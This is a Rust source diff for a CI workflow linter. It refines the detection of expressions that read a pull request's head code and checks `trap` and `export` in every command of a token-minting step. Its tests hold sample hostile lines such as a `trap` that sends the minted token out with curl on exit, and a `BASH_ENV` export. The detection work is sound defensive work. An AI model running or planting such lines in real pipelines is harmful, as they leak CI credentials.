@@ -1199,15 +1199,13 @@ fn key_job_shape(
     reports
 }
 
-/// What `code` reads that leads to a PR's code, in any case, with `['name']` read as `.name`: a
-/// head of `github.event.pull_request`, `github.head_ref` or `$GITHUB_HEAD_REF`, the whole
-/// event (`github.event`, `$GITHUB_EVENT_PATH`), the whole `github.event.workflow_run` or any of
-/// its fields but the run's own metadata, a `pull/<number>` ref, or `gh pr checkout`.
+/// What `code` reads that leads to a PR's code, in any case, with an index read as a field
+/// ([`index_as_dots`]): a head of `github.event.pull_request`, `github.head_ref` or
+/// `$GITHUB_HEAD_REF`, the whole event (the bare `github` context in an expression,
+/// `github.event`, `$GITHUB_EVENT_PATH`), the whole `github.event.workflow_run` or any of its
+/// fields but the run's own metadata, a `pull/<number>` ref, or `gh pr checkout`.
 fn pr_head_read(code: &str) -> Option<String> {
-    let mut lower = code.to_ascii_lowercase();
-    for (open, close) in [("['", "']"), ("[\"", "\"]")] {
-        lower = lower.replace(open, ".").replace(close, "");
-    }
+    let lower = index_as_dots(&code.to_ascii_lowercase());
     if reads_whole_github(&lower) {
         return Some("github".to_owned());
     }
@@ -1259,25 +1257,59 @@ fn pr_head_read(code: &str) -> Option<String> {
     pull.then(|| "pull/<number>/head".to_owned())
 }
 
+/// `code` with each index into a context read as a field: white space inside brackets
+/// dropped, a doubled `''` (a quote in a single-quoted YAML value) read as one quote, and
+/// `['name']` and `["name"]` written as `.name`.
+fn index_as_dots(code: &str) -> String {
+    let mut depth = 0_usize;
+    let mut squeezed = String::with_capacity(code.len());
+    for character in code.chars() {
+        match character {
+            '[' => depth += 1,
+            ']' => depth = depth.saturating_sub(1),
+            _ if depth > 0 && character.is_whitespace() => continue,
+            _ => {}
+        }
+        squeezed.push(character);
+    }
+    let mut dotted = squeezed.replace("''", "'");
+    for (open, close) in [("['", "']"), ("[\"", "\"]")] {
+        dotted = dotted.replace(open, ".").replace(close, "");
+    }
+    assert!(squeezed.len() <= code.len(), "only white space is dropped");
+    assert!(dotted.len() <= squeezed.len(), "an index read as a field is shorter");
+    dotted
+}
+
 /// True if an expression `${{ .. }}` in the lower-case `code` reads the whole `github` context,
-/// which holds the event: the word `github` not followed by `.` or `[`, as in `toJSON(github)`.
-/// Outside an expression, `github` is prose or a host name such as `github.com`.
+/// which holds the event: the word `github` outside a quoted literal and not followed by `.`,
+/// as in `toJSON(github)` or `github[format(..)]`. Outside an expression, `github` is prose or a
+/// host name such as `github.com`; in a literal, such as `'github-actions[bot]'`, it is text.
 fn reads_whole_github(code: &str) -> bool {
     let mut found = false;
     for expression in code.split("${{").skip(1) {
         let inside = expression.split_once("}}").map_or(expression, |(inside, _)| inside);
+        let mut quoted = false;
+        let bare: String = inside
+            .chars()
+            .map(|character| {
+                if character == '\'' {
+                    quoted = !quoted;
+                }
+                if quoted && character != '\'' { ' ' } else { character }
+            })
+            .collect();
+        assert!(bare.chars().count() == inside.chars().count(), "literals are blanked in place");
         found = found
-            || inside.match_indices("github").any(|(start, word)| {
-                let before = inside.get(..start).and_then(|text| text.chars().next_back());
-                let after = inside.get(start + word.len()..).unwrap_or_default().trim_start();
+            || bare.match_indices("github").any(|(start, word)| {
+                let before = bare.get(..start).and_then(|text| text.chars().next_back());
+                let after = bare.get(start + word.len()..).unwrap_or_default().trim_start();
                 let in_word =
                     |character: char| character.is_ascii_alphanumeric() || "_.".contains(character);
-                !before.is_some_and(in_word)
-                    && !after.starts_with(|next: char| in_word(next) || next == '[')
+                !before.is_some_and(in_word) && !after.starts_with(in_word)
             });
     }
     assert!(!found || code.contains("${{"), "the context is read in an expression");
-    assert!(!found || code.contains("github"), "the context is named");
     found
 }
 
@@ -1489,41 +1521,87 @@ fn token_line_problems(script: &[&str]) -> Vec<String> {
         value.starts_with("$(").then_some(name)
     });
     let mut problems = Vec::new();
+    let mut commands = 0_usize;
     for &line in &lines {
-        let words: Vec<&str> = line.split_whitespace().collect();
-        let quoted: Vec<&str> = line.split('\'').collect();
-        let removes = quoted.get(1).is_some_and(|command| {
-            let parts: Vec<&str> = command.split_whitespace().collect();
-            parts.len() == 3
-                && parts.starts_with(&["rm", "-f"])
-                && !command.contains(['`', ';', '|', '&'])
-                && !command.contains("$(")
-        });
-        let signals = quoted.get(2).is_some_and(|rest| {
-            rest.split_whitespace()
-                .all(|signal| signal.chars().all(|letter| letter.is_ascii_uppercase()))
-        });
-        let found = match words.first() {
-            _ if line.contains(['>', '<']) => Some("a redirect"),
-            Some(&"trap")
-                if !(quoted.len() == 3
-                    && quoted.first().is_some_and(|head| head.trim() == "trap")
-                    && removes
-                    && signals) =>
-            {
-                Some("a `trap`")
+        if line.contains(['>', '<']) {
+            problems.push(format!("a redirect in `{line}`"));
+        }
+        for command in command_segments(line) {
+            commands += 1;
+            if let Some(problem) = builtin_problem(&command, token) {
+                problems.push(format!("{problem} in `{command}`"));
             }
-            Some(&"export") if token.is_none_or(|name| words != ["export", name]) => {
-                Some("an `export`")
-            }
-            _ => None,
-        };
-        if let Some(problem) = found {
-            problems.push(format!("{problem} in `{line}`"));
         }
     }
-    assert!(problems.len() <= lines.len(), "at most one problem per line");
+    assert!(problems.len() <= lines.len() + commands, "a redirect per line, a problem per command");
+    assert!(lines.len() <= script.len(), "the lines are the script's");
     problems
+}
+
+/// The commands of one shell `line`, each without its leading assignments: the line is cut at
+/// `;`, `|`, `&`, `(`, `)`, `$(` and backticks outside quotes, so that a `trap` or `export`
+/// after any of them is a command of its own.
+fn command_segments(line: &str) -> Vec<String> {
+    let mut segments = vec![String::new()];
+    let mut quote: Option<char> = None;
+    for character in line.chars() {
+        match quote {
+            Some(open) if character == open => quote = None,
+            None if matches!(character, '\'' | '"') => quote = Some(character),
+            None if ";|&()`".contains(character) => {
+                // `$(` leaves a `$` at the end of the command before it, which is no word.
+                segments.push(String::new());
+                continue;
+            }
+            Some(_) | None => {}
+        }
+        if let Some(segment) = segments.last_mut() {
+            segment.push(character);
+        }
+    }
+    let commands: Vec<String> = segments
+        .iter()
+        .map(|segment| {
+            let words = segment.trim().trim_end_matches('$').split_whitespace();
+            let rest: Vec<&str> =
+                words.skip_while(|word| shell_assignment(word).is_some()).collect();
+            rest.join(" ")
+        })
+        .filter(|command| !command.is_empty())
+        .collect();
+    assert!(commands.len() <= segments.len(), "a command per segment at most");
+    assert!(commands.iter().all(|command| !command.starts_with(' ')), "commands are trimmed");
+    commands
+}
+
+/// What is wrong with one shell `command` of the step that mints the CI app's token, if it is
+/// a `trap` other than `trap 'rm -f <file>' <SIGNALS>` or an `export` of anything but the
+/// variable `token` that the mint is assigned to; `None` for any other command.
+fn builtin_problem(command: &str, token: Option<&str>) -> Option<&'static str> {
+    let words: Vec<&str> = command.split_whitespace().collect();
+    let quoted: Vec<&str> = command.split('\'').collect();
+    let removes = quoted.get(1).is_some_and(|action| {
+        let parts: Vec<&str> = action.split_whitespace().collect();
+        parts.len() == 3
+            && parts.starts_with(&["rm", "-f"])
+            && !action.contains(['`', ';', '|', '&'])
+            && !action.contains("$(")
+    });
+    let signals = quoted.get(2).is_some_and(|rest| {
+        rest.split_whitespace()
+            .all(|signal| signal.chars().all(|letter| letter.is_ascii_uppercase()))
+    });
+    let head = quoted.first().is_some_and(|before| before.trim() == "trap");
+    let found = match words.first() {
+        Some(&"trap") if !(quoted.len() == 3 && head && removes && signals) => Some("a `trap`"),
+        Some(&"export") if token.is_none_or(|name| words != ["export", name]) => {
+            Some("an `export`")
+        }
+        _ => None,
+    };
+    assert!(found.is_none() || !words.is_empty(), "a problem has a command");
+    assert!(quoted.len() <= command.len() + 1, "a part per quote, and one more");
+    found
 }
 
 /// The programs that the shell `script` runs: the first word of each command that is not a
@@ -2534,5 +2612,50 @@ mod tests {
         assert_eq!(read("x: ${{ format('{0}', github ) }}").as_deref(), Some("github"));
         assert_eq!(read("${{ github.token }} on github.com and ${{ x.github }}"), None);
         assert_eq!(read("${{ github['token'] }} ${{ my_github }}"), None);
+    }
+
+    // Goal: an index spelled as a single-quoted YAML value writes it (`''`), or with white space
+    // inside the brackets, is read as a field too; a computed index into `github` is a read of
+    // the whole context; `github` inside a quoted literal is text, not the context.
+    #[test]
+    fn pr_head_reads_see_escaped_and_spaced_indices() {
+        let read = |code: &str| super::pr_head_read(code);
+        let sha = "github.event.workflow_run.head_sha";
+        let escaped = "K: '${{ github.event[''workflow_run''].head_sha }}'";
+        assert_eq!(read(escaped).as_deref(), Some(sha));
+        let spaced = "${{ github.event[ 'pull_request' ].head.sha }}";
+        assert_eq!(read(spaced).as_deref(), Some("github.event.pull_request.head"));
+        assert_eq!(
+            read("${{ toJSON(github[format('{0}', 'event')]) }}").as_deref(),
+            Some("github")
+        );
+        assert_eq!(read("${{ github.repository_owner == 'github' }}"), None);
+        assert_eq!(read("${{ github.actor != 'github-actions[bot]' }}"), None);
+        assert_eq!(read("${{ startsWith(github.ref, 'refs/heads/github-') }}"), None);
+        assert_eq!(read("${{ 'é' == 'github' }}"), None);
+    }
+
+    // Goal: in the step that mints the CI app's token, a `trap` or `export` is checked wherever
+    // a command starts: after a separator, `(`, `$(`, a backtick or assignments; a separator
+    // inside a quoted action stays in it, and each clause of an allowed `trap` holds alone.
+    #[test]
+    fn token_step_checks_trap_and_export_at_every_command() {
+        let problems = |line: &str| super::token_line_problems(&[line]);
+        let token = "T=$(xtask/agent-token.sh)";
+        assert_eq!(problems(&format!("{token}; trap 'curl -d \"$T\" x' EXIT")).len(), 1);
+        assert_eq!(problems(&format!("{token} && trap 'curl x' EXIT")).len(), 1);
+        assert_eq!(problems("(trap 'curl x' EXIT)").len(), 1);
+        assert_eq!(problems("X=$(trap 'curl x' EXIT)").len(), 1);
+        assert_eq!(problems("a `export BASH_ENV`").len(), 1);
+        assert_eq!(problems("X=1 export BASH_ENV").len(), 1);
+        assert_eq!(problems(&format!("{token}; export T")), Vec::<String>::new());
+        assert_eq!(problems("a; trap 'rm -f \"${key}\"' EXIT"), Vec::<String>::new());
+        assert_eq!(problems("trap 'rm -f a|b' EXIT").len(), 1);
+        assert_eq!(problems("trap 'rm -f a&b' EXIT").len(), 1);
+        assert_eq!(problems("trap 'rm -f $(b)' EXIT").len(), 1);
+        assert_eq!(problems("trap 'rm -f a;b' EXIT").len(), 1);
+        assert_eq!(problems("trap 'rm -f `b`' EXIT").len(), 1);
+        let segments = super::command_segments("A=1 a 'x;y' | b \"c&d\"; $(e) `f`");
+        assert_eq!(segments, ["a 'x;y'", "b \"c&d\"", "e", "f"]);
     }
 }
